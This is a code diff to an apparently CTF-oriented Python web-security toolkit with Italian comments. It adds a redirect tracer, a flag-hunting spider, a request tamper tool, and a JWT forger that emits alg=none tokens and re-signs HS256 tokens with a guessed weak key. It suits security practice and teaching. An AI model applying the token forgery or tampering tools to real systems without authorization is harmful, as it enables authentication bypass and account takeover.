@@ -28,7 +28,9 @@ import json
 import time
 import base64
 import string
+import hmac
 import socket
+import hashlib
 import binascii
 import threading
 import urllib.request
@@ -424,6 +426,146 @@ def t_race(url=None, data=None, n=None):
     # per finestre strettissime (single-packet attack) serve Turbo Intruder.
 
 
+class _NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, *a):
+        return None  # non seguire: vogliamo vedere ogni hop
+
+
+_NOREDIR = urllib.request.build_opener(
+    urllib.request.HTTPCookieProcessor(_cj), _NoRedirect)
+
+
+def t_redir(url=None):
+    """Catena di redirect: mostra ogni hop con status, Location e cookie (Rick Roller)."""
+    url = url if url is not None else ask("URL: ")
+    for _ in range(15):
+        req = urllib.request.Request(url, headers={"User-Agent": "cysec"})
+        try:
+            r = _NOREDIR.open(req, timeout=15)
+            code, hdrs, body = r.status, r.headers, r.read().decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            code, hdrs, body = e.code, e.headers, e.read().decode("utf-8", "replace")
+        except Exception as e:
+            print(f"[-] {e}")
+            return
+        print(f"[{code}] {url}")
+        for k in ("Location", "Set-Cookie", "Refresh", "WWW-Authenticate"):
+            if k in hdrs:
+                print(f"    {k}: {hdrs[k]}")
+        show_flag(body)
+        show_flag(" ".join(f"{k}: {v}" for k, v in hdrs.items()))
+        loc = hdrs.get("Location")
+        if 300 <= code < 400 and loc:
+            url = urllib.parse.urljoin(url, loc)
+            continue
+        break
+
+
+def t_spider(url=None, maxp=None):
+    """Spider same-origin: segue i link e raccoglie commenti, campi nascosti e flag."""
+    url = url if url is not None else ask("URL di partenza: ")
+    if not re.match(r'^https?://', url):
+        url = "http://" + url
+    maxp = int(maxp) if maxp is not None else 40
+    base = urllib.parse.urlsplit(url).netloc
+    seen, queue, flags, comments = set(), [url], set(), set()
+    while queue and len(seen) < maxp:
+        u = queue.pop(0)
+        if u in seen:
+            continue
+        seen.add(u)
+        s, h, b, _ = http(u)
+        if s is None:
+            continue
+        for f in FLAG_RE.findall(b):
+            flags.add(f)
+        if "Set-Cookie" in h:
+            for f in FLAG_RE.findall(h["Set-Cookie"]):
+                flags.add(f)
+        for c in re.findall(r'<!--(.*?)-->', b, re.S):
+            c = c.strip()
+            if c and c not in comments:
+                comments.add(c)
+                print(f"  commento @ {u}\n    <!--{c[:200]}-->")
+                for f in FLAG_RE.findall(c):
+                    flags.add(f)
+        for hid in re.findall(r'<input[^>]*type=["\']hidden["\'][^>]*>', b, re.I):
+            print(f"  hidden @ {u}: {hid}")
+        for m in re.findall(r'(?:href|src|action)=["\']([^"\'#?]+)', b):
+            nu = urllib.parse.urljoin(u, m)
+            p = urllib.parse.urlsplit(nu)
+            if p.scheme in ("http", "https") and p.netloc == base and nu not in seen:
+                queue.append(nu)
+    print(f"[i] visitate {len(seen)} pagine")
+    for f in sorted(flags):
+        print(f"  [FLAG] {f}")
+    if not flags:
+        print("[-] nessuna flag: guarda commenti e hidden sopra, o prova un path dal recon")
+
+
+def t_req(method=None, url=None, data=None):
+    """Replay/tamper: invia una richiesta con metodo, header, cookie e body a scelta
+    (logica di prezzo/ruolo: Flags shop, virtualBank, NFT gallery)."""
+    method = (method if method is not None else (ask("Metodo [GET]: ") or "GET")).upper()
+    url = url if url is not None else ask("URL: ")
+    data = data if data is not None else ask("Body (k=v&k2=v2, vuoto = nessuno): ")
+    headers = {}
+    if method in ("POST", "PUT", "PATCH") and data and "=" in data and "{" not in data:
+        headers["Content-Type"] = "application/x-www-form-urlencoded"
+    while True:
+        h = ask("Header extra 'Nome: valore' (vuoto = fine): ")
+        if not h:
+            break
+        if ":" in h:
+            k, v = h.split(":", 1)
+            headers[k.strip()] = v.strip()
+    body = data.encode() if data else None
+    s, rh, b, el = http(url, data=body, method=method, headers=headers)
+    print(f"[{s}] {len(b)} byte {el:.2f}s")
+    for k in ("Location", "Set-Cookie", "WWW-Authenticate"):
+        if k in rh:
+            print(f"  {k}: {rh[k]}")
+    print("--- body (primi 800) ---")
+    print(b[:800])
+    show_flag(b)
+
+
+def _b64url(raw):
+    return base64.urlsafe_b64encode(raw).rstrip(b"=").decode()
+
+
+def t_jwt(tok=None):
+    """Decodifica un JWT e lo riforgia: alg=none oppure HS256 con una chiave debole (Admin's secret)."""
+    tok = tok if tok is not None else ask("Token JWT: ")
+    parts = tok.split(".")
+    if len(parts) < 2:
+        print("[-] non sembra un JWT (servono header.payload.firma)")
+        return
+    try:
+        header = json.loads(b64d(parts[0]))
+        payload = json.loads(b64d(parts[1]))
+    except Exception as e:
+        print(f"[-] decodifica fallita: {e}")
+        return
+    print("header :", header)
+    print("payload:", payload)
+    ch = ask("Modificare un claim? nome=valore (vuoto = no): ")
+    if "=" in ch:
+        k, v = ch.split("=", 1)
+        payload[k.strip()] = (True if v.strip() == "true" else
+                              False if v.strip() == "false" else v.strip())
+        print("payload modificato:", payload)
+    pl = _b64url(json.dumps(payload, separators=(",", ":")).encode())
+    hn = _b64url(b'{"alg":"none","typ":"JWT"}')
+    print("\n[alg=none] (se il server accetta 'none'):")
+    print(f"  {hn}.{pl}.")
+    secret = ask("Chiave per rifirmare HS256 (vuoto = salta): ")
+    if secret:
+        hh = _b64url(json.dumps({"alg": "HS256", "typ": "JWT"}, separators=(",", ":")).encode())
+        sig = _b64url(hmac.new(secret.encode(), f"{hh}.{pl}".encode(), hashlib.sha256).digest())
+        print(f"[HS256 con '{secret}']:\n  {hh}.{pl}.{sig}")
+
+
 SEC_HEADERS = {
     "Strict-Transport-Security": "HSTS: forza HTTPS",
     "Content-Security-Policy": "CSP: mitiga XSS/injection",
@@ -567,11 +709,15 @@ TOOLS = [
     ("ssrf", "SSRF", t_ssrf),
     ("csrf", "CSRF (PoC + rilevazione)", t_csrf),
     ("brute", "Brute Force / Credential Guessing", t_bruteforce),
-    ("decode", "Decoder / Encoder", t_decoder),
-    ("scan", "Network Scan (TCP)", t_scan),
-    ("recon", "Recon / Information Disclosure", t_recon),
+    ("redir", "Catena di redirect (hop + Location)", t_redir),
+    ("spider", "Spider same-origin (link, commenti, flag)", t_spider),
+    ("req", "Replay/tamper richiesta (metodo, header, body)", t_req),
+    ("jwt", "JWT: decodifica e riforgia (none / HS256)", t_jwt),
     ("cookie", "Cookie / Session / JWT", t_cookie),
     ("race", "Race Condition / Timing", t_race),
+    ("decode", "Decoder / Encoder", t_decoder),
+    ("recon", "Recon / Information Disclosure", t_recon),
+    ("scan", "Network Scan (TCP)", t_scan),
 ]
 CLI = {name: fn for name, _, fn in TOOLS}
 
